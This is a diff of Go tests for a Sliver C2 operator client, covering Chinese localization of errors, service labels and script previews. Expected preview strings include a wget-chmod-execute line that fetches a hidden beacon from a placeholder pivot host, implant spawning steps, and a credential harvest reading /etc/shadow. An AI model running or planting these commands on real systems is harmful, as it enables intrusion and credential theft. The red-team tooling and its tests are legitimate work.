@@ -2,10 +2,13 @@ package main
 
 import (
 	"encoding/json"
+	"errors"
 	"os"
 	"path/filepath"
 	"strings"
 	"testing"
+
+	"github.com/bishopfox/sliver/protobuf/sliverpb"
 )
 
 func TestAppLanguageAndDialogLabels(t *testing.T) {
@@ -52,7 +55,7 @@ func TestConfigStoreErrorsFollowLanguage(t *testing.T) {
 		wantRemove string
 	}{
 		{lang: "en", wantConfig: "invalid operator config: parse config:", wantRemove: "refusing to remove a config outside the known stores"},
-		{lang: "zh-CN", wantConfig: "操作员配置无效: parse config:", wantRemove: "拒绝删除已知配置目录之外的配置"},
+		{lang: "zh-CN", wantConfig: "操作员配置无效: 解析配置失败：", wantRemove: "拒绝删除已知配置目录之外的配置"},
 	} {
 		t.Run(tc.lang, func(t *testing.T) {
 			if err := app.SetLanguage(tc.lang); err != nil {
@@ -61,6 +64,9 @@ func TestConfigStoreErrorsFollowLanguage(t *testing.T) {
 			_, err := app.ImportConfig(outside)
 			if err == nil || !strings.Contains(err.Error(), tc.wantConfig) {
 				t.Fatalf("ImportConfig error = %v, want prefix/detail %q", err, tc.wantConfig)
+			}
+			if errors.Unwrap(err) == nil {
+				t.Fatal("ImportConfig no longer wraps the config parser error")
 			}
 			if tc.lang == "zh-CN" && strings.Contains(err.Error(), "invalid operator config") {
 				t.Fatalf("application prefix was not localized: %v", err)
@@ -192,4 +198,127 @@ func TestGenerateReportEmptyStatesAndLanguageSnapshot(t *testing.T) {
 		}
 	}
 	<-done
+}
+
+func TestConnectionErrorLocalization(t *testing.T) {
+	for _, tc := range []struct {
+		input string
+		want  string
+	}{
+		{"read config: open /tmp/a: b: permission denied", "读取配置失败：open /tmp/a: b: permission denied"},
+		{"parse config: invalid character 'D'", "解析配置失败：invalid character 'D'"},
+		{"load client cert/key: tls: raw detail", "加载客户端证书/密钥失败：tls: raw detail"},
+		{"failed to parse teamserver CA certificate", "解析 teamserver CA 证书失败"},
+		{"no server certificate received", "未收到服务器证书"},
+		{"dial 127.0.0.1:443: server cert verification failed: x509: Delete", "连接 127.0.0.1:443 失败：服务器证书验证失败：x509: Delete"},
+		{"dial raw-host:444: parse server cert: x509: Delete", "连接 raw-host:444 失败：解析服务器证书失败：x509: Delete"},
+		{"dial raw-host:444: context deadline exceeded", "连接 raw-host:444 失败：context deadline exceeded"},
+		{"remote RPC says Delete", "remote RPC says Delete"},
+	} {
+		if got := localizeConnectionMessage("zh-CN", tc.input); got != tc.want {
+			t.Errorf("localizeConnectionMessage(%q) = %q, want %q", tc.input, got, tc.want)
+		}
+		if got := localizeConnectionMessage("en", tc.input); got != tc.input {
+			t.Errorf("English connection error changed: %q", got)
+		}
+	}
+	cause := errors.New("parse server cert: raw certificate")
+	localized := localizeConnectionError("zh-CN", cause)
+	if !errors.Is(localized, cause) {
+		t.Fatal("localized connection error lost its wrapped cause")
+	}
+
+	path := filepath.Join(t.TempDir(), "bad.cfg")
+	if err := os.WriteFile(path, []byte("not json"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	app := &App{}
+	if err := app.SetLanguage("zh-CN"); err != nil {
+		t.Fatal(err)
+	}
+	result := app.Connect(path)
+	if !strings.HasPrefix(result.Error, "解析配置失败：") || strings.Contains(result.Error, "parse config") {
+		t.Fatalf("Connect returned an unlocalized config error: %q", result.Error)
+	}
+}
+
+func TestServiceViewLabelsAndRawFields(t *testing.T) {
+	details := &sliverpb.ServiceDetails{
+		Name: "RawService", DisplayName: "Delete", Description: "Running raw description",
+		Status: 4, StartupType: 2, BinPath: `C:\Raw Path\svc.exe`, Account: "LocalSystem",
+	}
+	view := serviceView(details, "zh-CN")
+	if view.Status != "正在运行" || view.StartupType != "自动" {
+		t.Fatalf("localized service labels = %q/%q", view.Status, view.StartupType)
+	}
+	if view.Name != details.Name || view.DisplayName != details.DisplayName || view.Description != details.Description || view.BinPath != details.BinPath || view.Account != details.Account {
+		t.Fatalf("service raw fields changed: %+v", view)
+	}
+	for code, want := range map[uint32]string{1: "已停止", 2: "正在启动", 3: "正在停止", 4: "正在运行", 5: "正在继续", 6: "正在暂停", 7: "已暂停", 99: "未知(99)"} {
+		if got := serviceStatusLabel(code, "zh-CN"); got != want {
+			t.Errorf("serviceStatusLabel(%d) = %q, want %q", code, got, want)
+		}
+	}
+	for code, want := range map[uint32]string{0: "引导", 1: "系统", 2: "自动", 3: "手动", 4: "已禁用"} {
+		if got := serviceStartupLabel(code, "zh-CN"); got != want {
+			t.Errorf("serviceStartupLabel(%d) = %q, want %q", code, got, want)
+		}
+	}
+	if got := serviceView(details, "en"); got.Status != "Running" || got.StartupType != "Automatic" {
+		t.Fatalf("English service labels = %q/%q", got.Status, got.StartupType)
+	}
+}
+
+func TestScriptPreviewLocalizationAndRawCommands(t *testing.T) {
+	app := &App{}
+	if err := app.SetLanguage("zh-CN"); err != nil {
+		t.Fatal(err)
+	}
+	result := app.ScriptPreview("abcdef123456", "ScriptSpawnLocal", map[string]string{"targetOS": "windows", "arch": "amd64", "profileName": "Delete"})
+	for _, want := range []string{
+		"=== 预览 / 试运行：ScriptSpawnLocal ===", "[Pivot 会话]：abcdef12",
+		"步骤 1：检查与配置匹配的活动监听器 'Delete'",
+		"步骤 2：生成信标植入体（OS: windows, Arch: amd64, 配置：Delete)",
+		`C:\Windows\Temp\spawn_123456.exe`, "步骤 6：轮询会话/信标",
+	} {
+		if !strings.Contains(result.Output, want) {
+			t.Errorf("localized spawn preview missing %q\n%s", want, result.Output)
+		}
+	}
+
+	ssh := app.ScriptPreview("session", "ScriptSSHDeploy", map[string]string{"targetHost": "Delete", "user": "raw-user", "beaconPath": "/tmp/a: b"})
+	rawCommand := "  wget -q http://<pivot_lan_ip>:<random_port>/<beacon_file> -O /tmp/.deploy_YYYYY && chmod +x /tmp/.deploy_YYYYY && /tmp/.deploy_YYYYY &"
+	for _, want := range []string{"步骤 1：读取本地信标文件：/tmp/a: b", "raw-user@Delete:22", rawCommand} {
+		if !strings.Contains(ssh.Output, want) {
+			t.Errorf("localized SSH preview missing %q\n%s", want, ssh.Output)
+		}
+	}
+	loot := app.ScriptPreview("session", "ScriptHarvestCreds", nil)
+	if !strings.Contains(loot.Output, "[已启用战利品路由]") || !strings.Contains(loot.Output, "/etc/shadow") {
+		t.Fatalf("localized loot preview is incomplete: %s", loot.Output)
+	}
+	unknown := app.ScriptPreview("session", "Delete", nil)
+	if unknown.Error != "未知脚本：Delete" {
+		t.Fatalf("unknown script error = %q", unknown.Error)
+	}
+
+	if err := app.SetLanguage("en"); err != nil {
+		t.Fatal(err)
+	}
+	english := app.ScriptPreview("session", "ScriptSpawnLocal", map[string]string{"profileName": "Delete"})
+	if !strings.Contains(english.Output, "=== PREVIEW / DRY-RUN: ScriptSpawnLocal ===") || !strings.Contains(english.Output, "Step 1:") {
+		t.Fatalf("English preview did not restore source labels: %s", english.Output)
+	}
+}
+
+func TestScriptMissingProfileErrorFollowsLanguage(t *testing.T) {
+	t.Setenv("HOME", t.TempDir())
+	app := &App{audit: newAuditLogger()}
+	if err := app.SetLanguage("zh-CN"); err != nil {
+		t.Fatal(err)
+	}
+	result := app.ScriptGetSystem("", "")
+	if result.Error != "请提供配置名称（已保存的植入体配置）" {
+		t.Fatalf("ScriptGetSystem missing-profile error = %q", result.Error)
+	}
 }
